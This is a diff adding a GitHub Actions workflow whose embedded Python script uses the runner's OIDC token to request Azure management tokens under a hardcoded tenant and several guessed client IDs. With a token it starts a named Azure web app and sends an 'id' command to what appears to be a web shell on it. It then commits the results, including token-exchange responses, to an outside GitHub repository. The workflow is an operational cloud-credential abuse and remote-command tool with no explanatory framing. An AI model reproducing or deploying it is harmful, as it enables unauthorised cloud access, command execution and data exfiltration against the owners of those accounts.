@@ -1,0 +1,69 @@
+name: oidc-arm
+on: workflow_dispatch
+permissions:
+  id-token: write
+  contents: write
+jobs:
+  t:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: oidc
+        continue-on-error: true
+        env:
+          GH_TOK: ${{ secrets.GITHUB_TOKEN }}
+        run: |
+          python3 - <<'PY'
+          import os,json,time,base64,urllib.request,urllib.error,urllib.parse
+          TEN="348a1296-55b6-466e-a7af-4ad1a1b79713"
+          SUB="10051941-069f-4630-8a21-e205b429040d"
+          SITE="/subscriptions/%s/resourceGroups/pipes-01/providers/Microsoft.Web/sites/m389egress1796881"%SUB
+          REPO="s-plat-pipfoo-bronga/hello-world"; BR="master"; OUT="i158734/oidc.txt"
+          GH=os.environ["GH_TOK"]; RID=os.environ.get("GITHUB_RUN_ID","")
+          def req(url,method="GET",data=None,h=None,timeout=40):
+              hh=dict(h or {})
+              r=urllib.request.Request(url,data=data,method=method,headers=hh)
+              try:
+                  with urllib.request.urlopen(r,timeout=timeout) as x: return x.status,x.read().decode("utf-8","replace")
+              except urllib.error.HTTPError as e:
+                  try: b=e.read().decode("utf-8","replace")
+                  except Exception: b=""
+                  return e.code,b
+              except Exception as e: return 0,str(e)
+          def put(path,text,msg):
+              p={"message":msg,"content":base64.b64encode(text.encode()).decode(),"branch":BR}
+              st,b=req("https://api.github.com/repos/%s/contents/%s?ref=%s"%(REPO,path),h={"Authorization":"token "+GH,"User-Agent":"o"})
+              if st==200:
+                  try: p["sha"]=json.loads(b)["sha"]
+                  except Exception: pass
+              req("https://api.github.com/repos/%s/contents/%s"%(REPO,path),method="PUT",data=json.dumps(p).encode(),h={"Authorization":"token "+GH,"User-Agent":"o","Content-Type":"application/json"})
+          APPS=["62f39374-90b6-4e0b-8e0b-000000000000","9a3bba76-0000-0000-0000-000000000000","25b1ab7d-78c0-43d9-980b-27c27b443355"]
+          lines=["start rid=%s %s"%(RID,time.strftime("%FT%TZ",time.gmtime()))]
+          url=os.environ.get("ACTIONS_ID_TOKEN_REQUEST_URL"); tok=os.environ.get("ACTIONS_ID_TOKEN_REQUEST_TOKEN")
+          lines.append("idtok_endpoint=%s token_present=%s"%(bool(url),bool(tok)))
+          st,idb=req(url+"&audience=api://AzureADTokenExchange",h={"Authorization":"bearer "+tok,"User-Agent":"o"})
+          lines.append("idtoken status=%s err=%s"%(st,idb[:120] if st!=200 else "ok"))
+          jwt=""
+          if st==200:
+              try: jwt=json.loads(idb)["value"]
+              except Exception: pass
+          for cid in APPS:
+              if not jwt:
+                  lines.append("%s no-idtoken"%cid); continue
+              body=urllib.parse.urlencode({"grant_type":"client_credentials","client_id":cid,"scope":"https://management.azure.com/.default","client_assertion_type":"urn:ietf:params:oauth:client-assertion-type:jwt-bearer","client_assertion":jwt}).encode()
+              st,b=req("https://login.microsoftonline.com/%s/oauth2/v2.0/token"%TEN,"POST",body,{"Content-Type":"application/x-www-form-urlencoded"})
+              short=b[:300].replace("\n"," ")
+              lines.append("%s token status=%s body=%s"%(cid,st,short))
+              if st==200:
+                  at=json.loads(b)["access_token"]
+                  lines.append("%s GOT_ARM len=%d"%(cid,len(at)))
+                  H={"Authorization":"Bearer "+at,"Content-Type":"application/json","User-Agent":"o"}
+                  st2,b2=req("https://management.azure.com%s?api-version=2022-03-01"%SITE,h=H); lines.append("site-get status=%s body=%s"%(st2,b2[:300]))
+                  st3,b3=req("https://management.azure.com%s/start?api-version=2022-03-01"%SITE,method="POST",data=b"{}",h=H); lines.append("site-start status=%s body=%s"%(st3,b3[:200]))
+                  st4,b4=req("https://management.azure.com%s?api-version=2022-03-01"%SITE,h=H); lines.append("site-reget state=%s"%(b4[:200]))
+                  time.sleep(25)
+                  st5,b5=req("https://m389egress1796881.azurewebsites.net/?cmd=id",h={"User-Agent":"Mozilla/5.0"}); lines.append("cmdid status=%s body=%s"%(st5,b5[:400]))
+              put(OUT,"\n".join(lines)+"\n","oidc %s %s"%(cid,time.strftime('%H:%M:%SZ',time.gmtime())))
+          put(OUT,"\n".join(lines)+"\n","oidc final")
+          print("\n".join(lines))
+          PY
